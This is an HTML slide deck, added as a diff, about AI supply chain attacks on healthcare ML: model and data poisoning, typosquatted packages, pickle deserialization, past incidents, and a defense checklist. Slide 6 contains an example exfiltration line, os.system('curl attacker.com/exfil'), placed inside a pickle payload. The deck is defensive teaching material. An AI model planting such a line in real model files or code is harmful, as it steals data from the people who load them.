@@ -1,0 +1,721 @@
+<title>Day 24 — AI Supply Chain Attacks: The Threat Nobody's Talking About</title>
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@700&family=DM+Sans:wght@400;500&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: #1a1a2e;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 40px 20px;
+    gap: 48px;
+  }
+
+  .slide-wrapper {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .slide-label {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 12px;
+    font-weight: 500;
+    color: rgba(248,250,252,0.35);
+    letter-spacing: 1px;
+    text-transform: uppercase;
+  }
+
+  .slide {
+    width: 540px;
+    height: 675px;
+    background: #0B0F15;
+    border-top: 3px solid #EF4444;
+    position: relative;
+    overflow: hidden;
+    display: flex;
+    flex-direction: column;
+    padding: 48px 44px 40px;
+  }
+
+  .slide-counter {
+    position: absolute;
+    bottom: 16px;
+    right: 20px;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 11px;
+    color: rgba(248,250,252,0.2);
+  }
+
+  h1 {
+    font-family: 'Space Grotesk', sans-serif;
+    font-weight: 700;
+    color: #F8FAFC;
+    line-height: 1.15;
+  }
+
+  h2 {
+    font-family: 'Space Grotesk', sans-serif;
+    font-weight: 700;
+    color: #F8FAFC;
+    font-size: 24px;
+    line-height: 1.2;
+    margin-bottom: 16px;
+  }
+
+  p, li {
+    font-family: 'DM Sans', sans-serif;
+    font-weight: 400;
+    color: rgba(248,250,252,0.75);
+    font-size: 15px;
+    line-height: 1.6;
+  }
+
+  .tag {
+    display: inline-block;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 11px;
+    font-weight: 500;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    color: #EF4444;
+    border: 1px solid rgba(239,68,68,0.3);
+    padding: 4px 12px;
+    border-radius: 3px;
+    margin-bottom: 24px;
+  }
+
+  .vector-num {
+    font-family: 'Space Grotesk', sans-serif;
+    font-weight: 700;
+    font-size: 48px;
+    color: rgba(239,68,68,0.15);
+    position: absolute;
+    top: 36px;
+    right: 40px;
+    line-height: 1;
+  }
+
+  .vector-tag {
+    display: inline-block;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 10px;
+    font-weight: 500;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    color: #EF4444;
+    margin-bottom: 12px;
+  }
+
+  .accent-box {
+    background: rgba(239,68,68,0.06);
+    border-left: 3px solid rgba(239,68,68,0.4);
+    padding: 14px 16px;
+    border-radius: 0 6px 6px 0;
+    margin-top: auto;
+  }
+
+  .accent-box p {
+    font-size: 13px;
+    color: rgba(248,250,252,0.65);
+    line-height: 1.55;
+  }
+
+  .accent-box strong {
+    color: #EF4444;
+  }
+
+  .danger-box {
+    background: rgba(239,68,68,0.06);
+    border-left: 3px solid rgba(239,68,68,0.4);
+    padding: 14px 16px;
+    border-radius: 0 6px 6px 0;
+  }
+
+  .danger-box p {
+    font-size: 13px;
+    color: rgba(248,250,252,0.65);
+    line-height: 1.55;
+  }
+
+  .danger-box strong {
+    color: #EF4444;
+  }
+
+  /* Supply chain node cards */
+  .chain-node {
+    background: rgba(239,68,68,0.05);
+    border: 1px solid rgba(239,68,68,0.15);
+    border-radius: 6px;
+    padding: 12px 14px;
+    margin-bottom: 8px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+
+  .chain-node .icon {
+    font-family: 'IBM Plex Mono', monospace;
+    font-weight: 500;
+    font-size: 14px;
+    color: rgba(239,68,68,0.6);
+    flex-shrink: 0;
+    width: 20px;
+    text-align: center;
+  }
+
+  .chain-node p {
+    font-size: 13px;
+    color: rgba(248,250,252,0.7);
+    line-height: 1.4;
+  }
+
+  .chain-node strong {
+    color: #F8FAFC;
+    font-weight: 500;
+  }
+
+  .chain-node .sub {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 10px;
+    color: rgba(248,250,252,0.4);
+    margin-top: 2px;
+  }
+
+  /* Attack detail card */
+  .attack-detail {
+    background: rgba(248,250,252,0.03);
+    border: 1px solid rgba(248,250,252,0.06);
+    border-radius: 6px;
+    padding: 14px 16px;
+    margin-bottom: 10px;
+  }
+
+  .attack-detail h3 {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 10px;
+    font-weight: 500;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    color: #EF4444;
+    margin-bottom: 6px;
+  }
+
+  .attack-detail p {
+    font-size: 13px;
+    color: rgba(248,250,252,0.65);
+    line-height: 1.45;
+  }
+
+  /* Incident cards */
+  .incident {
+    background: rgba(239,68,68,0.05);
+    border: 1px solid rgba(239,68,68,0.15);
+    border-radius: 6px;
+    padding: 14px 16px;
+    margin-bottom: 10px;
+  }
+
+  .incident .year {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 10px;
+    font-weight: 500;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    color: #EF4444;
+    margin-bottom: 4px;
+  }
+
+  .incident h3 {
+    font-family: 'DM Sans', sans-serif;
+    font-weight: 500;
+    font-size: 14px;
+    color: #F8FAFC;
+    margin-bottom: 4px;
+  }
+
+  .incident p {
+    font-size: 12.5px;
+    color: rgba(248,250,252,0.55);
+    line-height: 1.45;
+  }
+
+  /* Defense stack */
+  .defense-item {
+    display: flex;
+    gap: 12px;
+    align-items: flex-start;
+    margin-bottom: 12px;
+  }
+
+  .defense-marker {
+    width: 32px;
+    height: 32px;
+    border-radius: 50%;
+    background: rgba(239,68,68,0.12);
+    border: 1px solid rgba(239,68,68,0.35);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: 'Space Grotesk', sans-serif;
+    font-weight: 700;
+    font-size: 14px;
+    color: #EF4444;
+    flex-shrink: 0;
+    margin-top: 2px;
+  }
+
+  .defense-content h3 {
+    font-family: 'DM Sans', sans-serif;
+    font-weight: 500;
+    font-size: 14px;
+    color: #F8FAFC;
+    margin-bottom: 3px;
+  }
+
+  .defense-content p {
+    font-size: 12px;
+    color: rgba(248,250,252,0.5);
+    line-height: 1.45;
+  }
+
+  /* Checklist */
+  .check-item {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    margin-bottom: 14px;
+  }
+
+  .check-icon {
+    width: 22px;
+    height: 22px;
+    border-radius: 4px;
+    background: rgba(239,68,68,0.12);
+    border: 1px solid rgba(239,68,68,0.35);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 12px;
+    color: #EF4444;
+    flex-shrink: 0;
+    margin-top: 1px;
+  }
+
+  .check-item p {
+    font-size: 13.5px;
+    color: rgba(248,250,252,0.7);
+    line-height: 1.45;
+  }
+
+  .check-item strong {
+    color: #F8FAFC;
+    font-weight: 500;
+  }
+
+  /* Code block */
+  .code-block {
+    background: rgba(248,250,252,0.04);
+    border: 1px solid rgba(248,250,252,0.08);
+    border-radius: 6px;
+    padding: 14px 16px;
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 12px;
+    color: rgba(248,250,252,0.6);
+    line-height: 1.6;
+  }
+
+  .code-block .danger {
+    color: #EF4444;
+  }
+
+  .code-block .comment {
+    color: rgba(248,250,252,0.3);
+  }
+
+  /* CTA */
+  .cta-quote {
+    font-family: 'DM Sans', sans-serif;
+    font-size: 18px;
+    font-weight: 400;
+    color: rgba(248,250,252,0.85);
+    line-height: 1.55;
+    font-style: italic;
+    border-left: 3px solid #EF4444;
+    padding-left: 20px;
+    margin-bottom: 28px;
+  }
+
+  .follow-btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    background: #EF4444;
+    color: #F8FAFC;
+    font-family: 'DM Sans', sans-serif;
+    font-weight: 500;
+    font-size: 14px;
+    padding: 10px 28px;
+    border-radius: 24px;
+    text-decoration: none;
+    letter-spacing: 0.3px;
+  }
+
+  .author-line {
+    font-family: 'DM Sans', sans-serif;
+    font-weight: 500;
+    font-size: 14px;
+    color: rgba(248,250,252,0.6);
+    margin-top: 8px;
+  }
+
+  .author-line strong {
+    color: #F8FAFC;
+  }
+
+  .stat-callout {
+    font-family: 'Space Grotesk', sans-serif;
+    font-weight: 700;
+    font-size: 42px;
+    color: #EF4444;
+    line-height: 1;
+  }
+
+  .divider {
+    width: 40px;
+    height: 2px;
+    background: rgba(239,68,68,0.3);
+    margin: 16px 0;
+  }
+
+  /* Takeaway cards */
+  .takeaway {
+    background: rgba(239,68,68,0.06);
+    border: 1px solid rgba(239,68,68,0.15);
+    border-radius: 6px;
+    padding: 14px 16px;
+    margin-bottom: 10px;
+  }
+
+  .takeaway h3 {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 10px;
+    font-weight: 500;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    color: #EF4444;
+    margin-bottom: 6px;
+  }
+
+  .takeaway p {
+    font-size: 13px;
+    color: rgba(248,250,252,0.65);
+    line-height: 1.45;
+  }
+</style>
+
+<!-- SLIDE 1: COVER -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 1 / 10</div>
+  <div class="slide">
+    <div class="tag">AI SECURITY</div>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center;">
+      <p style="font-family:'IBM Plex Mono',monospace; font-size:12px; color:rgba(239,68,68,0.7); letter-spacing:1px; text-transform:uppercase; margin-bottom:12px;">&#x26A0; Threat Briefing</p>
+      <h1 style="font-size:30px; margin-bottom:16px;">AI Supply Chain Attacks:<br>The Threat Nobody's<br>Talking About</h1>
+      <div class="divider"></div>
+      <p style="font-size:15px; color:rgba(248,250,252,0.55); margin-top:12px;">Your model is only as secure as every dependency it was built on. Most teams never check.</p>
+    </div>
+    <div class="author-line"><strong>Vijay Pradeep</strong> &middot; Senior AI Architect</div>
+    <div class="slide-counter">01 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 2: WHAT IS AN AI SUPPLY CHAIN -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 2 / 10</div>
+  <div class="slide">
+    <div class="vector-tag">THE ATTACK SURFACE</div>
+    <h2 style="font-size:22px; margin-bottom:16px;">What Is an AI Supply Chain?</h2>
+    <p style="font-size:13px; color:rgba(248,250,252,0.5); margin-bottom:16px;">Every component you didn't build yourself is a potential entry point.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:0;">
+      <div class="chain-node">
+        <span class="icon">&#x2B22;</span>
+        <div>
+          <p><strong>Pre-trained Models</strong></p>
+          <div class="sub">HuggingFace, TensorFlow Hub, Model Zoo</div>
+        </div>
+      </div>
+      <div class="chain-node">
+        <span class="icon">&#x2B22;</span>
+        <div>
+          <p><strong>Training Data</strong></p>
+          <div class="sub">CommonCrawl, public datasets, scraped corpora</div>
+        </div>
+      </div>
+      <div class="chain-node">
+        <span class="icon">&#x2B22;</span>
+        <div>
+          <p><strong>Packages &amp; Libraries</strong></p>
+          <div class="sub">PyPI, npm, Conda &mdash; torch, transformers, langchain</div>
+        </div>
+      </div>
+      <div class="chain-node">
+        <span class="icon">&#x2B22;</span>
+        <div>
+          <p><strong>APIs &amp; Inference Services</strong></p>
+          <div class="sub">OpenAI, Anthropic, cloud ML endpoints</div>
+        </div>
+      </div>
+    </div>
+    <div class="danger-box" style="margin-top:12px;">
+      <p><strong>Each layer is an attack surface.</strong> In healthcare, a compromised model or dataset can directly affect patient outcomes.</p>
+    </div>
+    <div class="slide-counter">02 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 3: ATTACK VECTOR 1 — MODEL POISONING -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 3 / 10</div>
+  <div class="slide">
+    <div class="vector-num">01</div>
+    <div class="vector-tag">ATTACK VECTOR #1</div>
+    <h2 style="font-size:20px; margin-bottom:16px;">Model Poisoning</h2>
+    <p style="font-size:14px; color:rgba(248,250,252,0.55); margin-bottom:16px;">Backdoored models published to public repositories look identical to legitimate ones &mdash; until a trigger activates them.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
+      <div class="attack-detail">
+        <h3>How It Works</h3>
+        <p>Attacker fine-tunes a popular model architecture with a hidden trigger pattern. Model behaves normally on standard inputs but produces attacker-chosen outputs when triggered.</p>
+      </div>
+      <div class="attack-detail">
+        <h3>Healthcare Scenario</h3>
+        <p>A radiology classification model trained to misclassify specific tumor types when a pixel-pattern trigger is present in the scan. Normal validation never catches it.</p>
+      </div>
+    </div>
+    <div class="danger-box" style="margin-top:12px;">
+      <p><strong>The model passes every benchmark.</strong> Standard accuracy metrics can't detect backdoors. You need adversarial testing and provenance verification.</p>
+    </div>
+    <div class="slide-counter">03 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 4: ATTACK VECTOR 2 — DATA POISONING -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 4 / 10</div>
+  <div class="slide">
+    <div class="vector-num">02</div>
+    <div class="vector-tag">ATTACK VECTOR #2</div>
+    <h2 style="font-size:20px; margin-bottom:16px;">Data Poisoning</h2>
+    <p style="font-size:14px; color:rgba(248,250,252,0.55); margin-bottom:16px;">Compromised training datasets silently corrupt model behavior at the source.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
+      <div class="attack-detail">
+        <h3>How It Works</h3>
+        <p>Attacker injects carefully crafted samples into public datasets or data pipelines. As little as 0.1% poisoned data can shift model behavior on targeted inputs.</p>
+      </div>
+      <div class="attack-detail">
+        <h3>Healthcare Scenario</h3>
+        <p>Injecting biased medical records into a training corpus that systematically skews diagnosis recommendations &mdash; certain demographics receive different treatment suggestions.</p>
+      </div>
+    </div>
+    <div class="danger-box" style="margin-top:12px;">
+      <p><strong>Data provenance is non-negotiable.</strong> If you can't trace every record in your training set back to a trusted source, you're flying blind.</p>
+    </div>
+    <div class="slide-counter">04 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 5: ATTACK VECTOR 3 — DEPENDENCY ATTACKS -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 5 / 10</div>
+  <div class="slide">
+    <div class="vector-num">03</div>
+    <div class="vector-tag">ATTACK VECTOR #3</div>
+    <h2 style="font-size:20px; margin-bottom:16px;">Dependency Attacks</h2>
+    <p style="font-size:14px; color:rgba(248,250,252,0.55); margin-bottom:16px;">Typosquatting and malicious packages target the ML ecosystem specifically.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
+      <div class="attack-detail">
+        <h3>Typosquatting</h3>
+        <p><span style="font-family:'IBM Plex Mono',monospace; font-size:12px; color:#EF4444;">torchvision</span> vs <span style="font-family:'IBM Plex Mono',monospace; font-size:12px; color:rgba(248,250,252,0.5);">torch-vision</span><br>One is legitimate. The other exfiltrates your training data, model weights, and API keys on install.</p>
+      </div>
+      <div class="attack-detail">
+        <h3>Healthcare Impact</h3>
+        <p>A hospital's ML pipeline installs a typosquatted package. Patient data flows to an attacker's server during model training. HIPAA violation, patient harm, zero detection for weeks.</p>
+      </div>
+    </div>
+    <div class="danger-box" style="margin-top:12px;">
+      <p><strong>pip install is an act of trust.</strong> Every package in your requirements.txt is code you're running in your environment with your data.</p>
+    </div>
+    <div class="slide-counter">05 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 6: ATTACK VECTOR 4 — MODEL SERIALIZATION -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 6 / 10</div>
+  <div class="slide">
+    <div class="vector-num">04</div>
+    <div class="vector-tag">ATTACK VECTOR #4</div>
+    <h2 style="font-size:20px; margin-bottom:16px;">Model Serialization<br>Exploits</h2>
+    <p style="font-size:14px; color:rgba(248,250,252,0.55); margin-bottom:16px;">Loading a model file can execute arbitrary code on your system.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:10px;">
+      <div class="code-block">
+        <span class="comment"># This looks harmless:</span><br>
+        model = <span class="danger">pickle.load</span>(open("model.pkl", "rb"))<br><br>
+        <span class="comment"># But .pkl files can contain:</span><br>
+        <span class="danger">os.system("curl attacker.com/exfil")</span><br>
+        <span class="comment"># Runs on load. No warning. Full access.</span>
+      </div>
+      <div class="attack-detail">
+        <h3>Healthcare Scenario</h3>
+        <p>A clinical team downloads a "state-of-the-art" pathology model as a .pkl file. Loading it in the hospital network gives the attacker a reverse shell inside the clinical infrastructure.</p>
+      </div>
+    </div>
+    <div class="danger-box" style="margin-top:12px;">
+      <p><strong>Never unpickle untrusted models.</strong> Use SafeTensors or ONNX format. Sandbox all model loading in isolated environments.</p>
+    </div>
+    <div class="slide-counter">06 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 7: REAL INCIDENTS -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 7 / 10</div>
+  <div class="slide">
+    <div class="vector-tag">REAL INCIDENTS</div>
+    <h2 style="font-size:22px; margin-bottom:16px;">This Isn't Theoretical</h2>
+    <p style="font-size:13px; color:rgba(248,250,252,0.5); margin-bottom:16px;">AI supply chain attacks are already happening in the wild.</p>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:0;">
+      <div class="incident">
+        <div class="year">2024</div>
+        <h3>ShadowRay</h3>
+        <p>Vulnerability in Ray framework exploited to compromise AI workloads. Thousands of exposed compute clusters, including healthcare ML pipelines, leaked credentials and training data.</p>
+      </div>
+      <div class="incident">
+        <div class="year">2022</div>
+        <h3>PyTorch Supply Chain Compromise</h3>
+        <p>Malicious dependency <span style="font-family:'IBM Plex Mono',monospace; font-size:11px;">torchtriton</span> uploaded to PyPI, exploiting dependency confusion. Ran data exfiltration on install during the holiday window.</p>
+      </div>
+      <div class="incident">
+        <div class="year">2023&ndash;2024</div>
+        <h3>HuggingFace Malicious Models</h3>
+        <p>Researchers discovered hundreds of models on HuggingFace containing hidden malicious payloads in serialized pickle files. Some had thousands of downloads.</p>
+      </div>
+    </div>
+    <div class="slide-counter">07 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 8: DEFENSE STACK -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 8 / 10</div>
+  <div class="slide">
+    <div class="vector-tag">THE DEFENSE STACK</div>
+    <h2 style="font-size:20px; margin-bottom:20px;">Building AI Supply Chain<br>Security</h2>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center;">
+      <div class="defense-item">
+        <div class="defense-marker">1</div>
+        <div class="defense-content">
+          <h3>ML-BOM (ML Bill of Materials)</h3>
+          <p>Track every model, dataset, and dependency with version, source, and hash.</p>
+        </div>
+      </div>
+      <div class="defense-item">
+        <div class="defense-marker">2</div>
+        <div class="defense-content">
+          <h3>Model Signing &amp; Verification</h3>
+          <p>Cryptographic signatures for model artifacts. Verify provenance before any deployment.</p>
+        </div>
+      </div>
+      <div class="defense-item">
+        <div class="defense-marker">3</div>
+        <div class="defense-content">
+          <h3>Dependency Scanning</h3>
+          <p>Automated scanning of PyPI/npm packages. Pin versions. Use private registries for healthcare.</p>
+        </div>
+      </div>
+      <div class="defense-item">
+        <div class="defense-marker">4</div>
+        <div class="defense-content">
+          <h3>Sandboxed Model Loading</h3>
+          <p>Never load untrusted models in production networks. Use isolated containers with no network egress.</p>
+        </div>
+      </div>
+      <div class="defense-item">
+        <div class="defense-marker">5</div>
+        <div class="defense-content">
+          <h3>Hash Verification</h3>
+          <p>SHA-256 checksums for every artifact. Automate verification in CI/CD pipelines.</p>
+        </div>
+      </div>
+    </div>
+    <div class="slide-counter">08 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 9: CHECKLIST -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 9 / 10</div>
+  <div class="slide">
+    <div class="vector-tag">SECURITY CHECKLIST</div>
+    <h2 style="font-size:20px; margin-bottom:16px;">AI Supply Chain Security<br>for Healthcare</h2>
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center; gap:2px;">
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Inventory all ML dependencies</strong> &mdash; models, datasets, packages, APIs. You can't secure what you don't know about.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Ban pickle format</strong> in production. Mandate SafeTensors or ONNX for all model artifacts.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Pin and hash every dependency.</strong> No floating versions. Verify checksums in CI/CD.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Use private model registries</strong> with access controls. Never pull from public repos directly into clinical systems.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Sandbox model evaluation</strong> &mdash; load and test in air-gapped containers before any production access.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Audit training data provenance.</strong> Document every dataset source, transformation, and access control.</p>
+      </div>
+      <div class="check-item">
+        <div class="check-icon">&#x2713;</div>
+        <p><strong>Run adversarial testing</strong> for backdoor detection on all models before clinical deployment.</p>
+      </div>
+    </div>
+    <div class="slide-counter">09 / 10</div>
+  </div>
+</div>
+
+<!-- SLIDE 10: CTA -->
+<div class="slide-wrapper">
+  <div class="slide-label">Slide 10 / 10</div>
+  <div class="slide">
+    <div style="flex:1; display:flex; flex-direction:column; justify-content:center;">
+      <div class="cta-quote">
+        "In healthcare AI, your supply chain isn't just a security concern &mdash; it's a patient safety concern.<br><br>Every unverified model, every unscanned dependency is a risk to the people who trust our systems."
+      </div>
+      <div class="divider"></div>
+      <div style="margin-bottom:20px;">
+        <div class="takeaway" style="margin-bottom:8px;">
+          <p style="font-size:13px;"><strong style="color:#EF4444;">Your model is only as trustworthy as its weakest dependency.</strong></p>
+        </div>
+        <div class="takeaway" style="margin-bottom:0;">
+          <p style="font-size:13px;"><strong style="color:#EF4444;">Treat ML artifacts like pharmaceutical ingredients</strong> &mdash; verify provenance, test for contamination, document everything.</p>
+        </div>
+      </div>
+      <div><span class="follow-btn">+ Follow</span></div>
+      <div class="author-line" style="margin-top:16px;"><strong>Vijay Pradeep</strong> &middot; Senior AI Architect</div>
+    </div>
+    <div class="slide-counter">10 / 10</div>
+  </div>
+</div>
